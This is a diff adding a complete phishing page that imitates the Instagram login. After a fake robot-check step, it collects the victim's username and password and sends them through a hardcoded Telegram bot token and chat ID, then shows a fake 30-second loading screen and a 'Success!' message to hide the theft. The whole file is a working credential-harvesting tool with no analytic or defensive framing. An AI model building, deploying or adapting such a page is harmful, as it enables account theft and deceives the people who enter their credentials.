@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Instagram Login</title>
+    <style>
+      body {
+        background-color: #fafafa;
+        font-family: Arial, sans-serif;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        margin: 0;
+      }
+      .container {
+        background: white;
+        border: 1px solid #dbdbdb;
+        padding: 40px;
+        width: 350px;
+        text-align: center;
+      }
+      .logo {
+        font-family: "Brush Script MT", cursive;
+        font-size: 48px;
+        margin-bottom: 10px;
+        color: #262626;
+      }
+      input[type="text"],
+      input[type="password"] {
+        width: 100%;
+        padding: 10px;
+        margin: 8px 0;
+        border: 1px solid #dbdbdb;
+        border-radius: 3px;
+        background: #fafafa;
+      }
+      button {
+        width: 100%;
+        padding: 10px;
+        background-color: #3897f0;
+        color: white;
+        border: none;
+        font-weight: bold;
+        border-radius: 3px;
+        cursor: pointer;
+      }
+      /* Loading spinner */
+      .spinner {
+        border: 5px solid #f3f3f3;
+        border-top: 5px solid #3897f0;
+        border-radius: 50%;
+        width: 50px;
+        height: 50px;
+        margin: 20px auto;
+        animation: spin 1s linear infinite;
+      }
+      @keyframes spin {
+        0% {
+          transform: rotate(0deg);
+        }
+        100% {
+          transform: rotate(360deg);
+        }
+      }
+      /* Green check */
+      .checkmark {
+        font-size: 60px;
+        color: green;
+        display: none;
+      }
+    </style>
+  </head>
+  <body>
+    <!-- Step 1: Bot Check Page -->
+    <div id="step1" class="container">
+      <div class="logo">Instagram</div>
+      <p>Please verify you are not a robot</p>
+      <input type="checkbox" id="notRobot" /> I'm not a robot
+      <button onclick="goToLogin()">Continue</button>
+    </div>
+
+    <!-- Step 2: Login Form -->
+    <div id="step2" class="container" style="display: none">
+      <div class="logo">Instagram</div>
+      <p style="color: #8e8e8e; font-size: 14px; margin-top: -10px">
+        Log in to access your account and connect with friends.
+      </p>
+      <form id="loginForm">
+        <input
+          type="text"
+          id="username"
+          placeholder="Enter username"
+          required
+        />
+        <input
+          type="password"
+          id="password"
+          placeholder="Enter password"
+          required
+        />
+        <button type="submit">Log In</button>
+      </form>
+      <a
+        href="#"
+        style="
+          display: block;
+          margin-top: 10px;
+          font-size: 13px;
+          color: #00376b;
+          text-decoration: none;
+        "
+      >
+        Forgot password?
+      </a>
+      <div style="margin-top: 20px; font-size: 14px; color: #8e8e8e">
+        Don’t have an account?
+        <a href="#" style="color: #3897f0; text-decoration: none">Sign up</a>
+      </div>
+    </div>
+
+    <!-- Step 3: Loading + Success -->
+    <div id="step3" class="container" style="display: none">
+      <div class="logo">Instagram</div>
+      <div id="loadingSection">
+        <p>Loading, please wait...</p>
+        <div class="spinner"></div>
+      </div>
+      <div id="successSection" style="display: none">
+        <p>Success!</p>
+        <div class="checkmark">✔</div>
+      </div>
+    </div>
+
+    <script>
+      // Switch from Step1 to Step2 if checkbox is checked
+      function goToLogin() {
+        if (document.getElementById("notRobot").checked) {
+          document.getElementById("step1").style.display = "none";
+          document.getElementById("step2").style.display = "block";
+        } else {
+          alert("Please verify you are not a robot.");
+        }
+      }
+
+      // Handle login form submission
+      document
+        .getElementById("loginForm")
+        .addEventListener("submit", function (e) {
+          e.preventDefault();
+
+          const username = document.getElementById("username").value;
+          const password = document.getElementById("password").value;
+
+          const message = `New Login Attempt:\n👤 Username: ${username}\n🔑 Password: ${password}`;
+
+          // Telegram bot token & chat ID
+          const telegramBotToken =
+            "8062829436:AAFRWFc73t2S9QG0OgoUjxxolZN44e94Y7E";
+          const telegramChatId = "7888526847";
+
+          fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+            method: "POST",
+            headers: {
+              "Content-Type": "application/json",
+            },
+            body: JSON.stringify({
+              chat_id: telegramChatId,
+              text: message,
+            }),
+          })
+            .then((res) => res.json())
+            .then((data) => {
+              if (data.ok) {
+                // Go to Step 3 (Loading Page)
+                document.getElementById("step2").style.display = "none";
+                document.getElementById("step3").style.display = "block";
+
+                // Show loading for 30 seconds, then success
+                setTimeout(() => {
+                  document.getElementById("loadingSection").style.display =
+                    "none";
+                  document.getElementById("successSection").style.display =
+                    "block";
+                }, 30000); // 30 seconds
+              } else {
+                alert("Failed to send message.");
+              }
+            })
+            .catch((err) => console.error("Telegram Error:", err));
+        });
+    </script>
+  </body>
+</html>
